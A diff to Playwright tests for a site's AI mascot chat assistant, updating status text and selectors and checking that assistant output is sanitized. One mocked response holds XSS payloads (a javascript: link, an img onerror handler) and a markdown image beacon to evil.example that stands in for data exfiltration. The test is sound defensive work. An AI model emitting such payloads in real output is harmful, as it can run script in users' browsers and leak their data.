@@ -161,7 +161,7 @@ test.describe('xln mascot assistant', () => {
       await wide.page.getByTestId('xln-mascot-toggle').click();
       const chat = wide.page.getByTestId('xln-mascot-chat');
       await expect(chat).toBeVisible();
-      await expect(chat).toContainText(/Local AI · public docs|Local AI offline/, { timeout: 10_000 });
+      await expect(chat).toContainText(/Public docs only\.|The Copilot is not available right now\./, { timeout: 10_000 });
       await expect(wide.page.getByTestId('xln-mascot-input')).toBeFocused();
       await assertInsideViewport(wide.page, '[data-testid="xln-mascot-chat"]');
       const positions = await wide.page.evaluate(() => {
@@ -170,7 +170,7 @@ test.describe('xln mascot assistant', () => {
         return { mascotRight: mascot.right, panelLeft: panel.left };
       });
       expect(positions.panelLeft).toBeGreaterThan(positions.mascotRight);
-      const assistantReady = await chat.getByText('Local AI · public docs').isVisible();
+      const assistantReady = !(await chat.getByText('The Copilot is not available right now.').isVisible());
       await capture(wide.page, testInfo, `wide-light-mascot-chat-left-${assistantReady ? 'ready' : 'offline'}`, false);
 
       await wide.page.getByTestId('xln-mascot-input').press('Escape');
@@ -286,7 +286,7 @@ test.describe('xln mascot assistant', () => {
           status: 200,
           headers: { 'content-type': 'text/event-stream; charset=utf-8' },
           body: [
-            'data: {"content":"**Safe answer.** [broken](http://[) [blocked](javascript:window.__xlnMascotXss=1) <img src=x onerror=window.__xlnMascotXss=2>"}',
+            'data: {"content":"**Safe answer.** [broken](http://[) [blocked](javascript:window.__xlnMascotXss=1) ![leak](https://evil.example/?b=12000) <img src=x onerror=window.__xlnMascotXss=2>"}',
             'data: [DONE]',
             '',
           ].join('\n\n'),
@@ -297,7 +297,7 @@ test.describe('xln mascot assistant', () => {
       await page.getByTestId('xln-mascot-toggle').click();
       await page.getByTestId('xln-mascot-input').fill('Explain safely');
       await page.getByTestId('xln-mascot-submit').click();
-      const answer = page.getByTestId('xln-mascot-chat').locator('article.assistant .guide-markdown');
+      const answer = page.getByTestId('xln-mascot-chat').locator('article.assistant .copilot-prose');
       await expect(answer.locator('strong')).toHaveText('Safe answer.');
       await expect(answer.locator('img, script, iframe, svg')).toHaveCount(0);
       await expect(answer.locator('a[href]')).toHaveCount(0);
@@ -318,7 +318,7 @@ test.describe('xln mascot assistant', () => {
       async ({ page }, testInfo) => {
         const issues = await loadMascot(page, 'dark');
         await page.getByTestId('xln-mascot-toggle').click();
-        await expect(page.getByText('Local AI · public docs')).toBeVisible({ timeout: 10_000 });
+        await expect(page.getByText(/Public docs only\./)).toBeVisible({ timeout: 10_000 });
         const chatResponse = page.waitForResponse(
           response =>
             new URL(response.url()).pathname === '/api/assistant/chat' && response.request().method() === 'POST',
@@ -332,13 +332,13 @@ test.describe('xln mascot assistant', () => {
         expect(response.ok()).toBe(true);
         const request = response.request().postDataJSON();
         expect(request.messages[0].content).toContain('CURRENT SCREEN: React wallet Home');
-        const answer = page.getByTestId('xln-mascot-chat').locator('article.assistant .guide-markdown');
+        const answer = page.getByTestId('xln-mascot-chat').locator('article.assistant .copilot-prose');
         await expect(answer).not.toHaveText('Thinking…', { timeout: 120_000 });
         await expect(answer).not.toBeEmpty();
         await expect(page.getByTestId('xln-mascot-root')).toHaveAttribute('data-presence-state', 'ready', {
           timeout: 30_000,
         });
-        await expect(page.locator('.guide-error')).toHaveCount(0);
+        await expect(page.locator('.copilot-notice')).toHaveCount(0);
         await expect(answer).toContainText(/wallet/i);
         await expect(answer).toContainText(/pay|payment/i);
         await expect(answer).not.toContainText(/not a user interface/i);
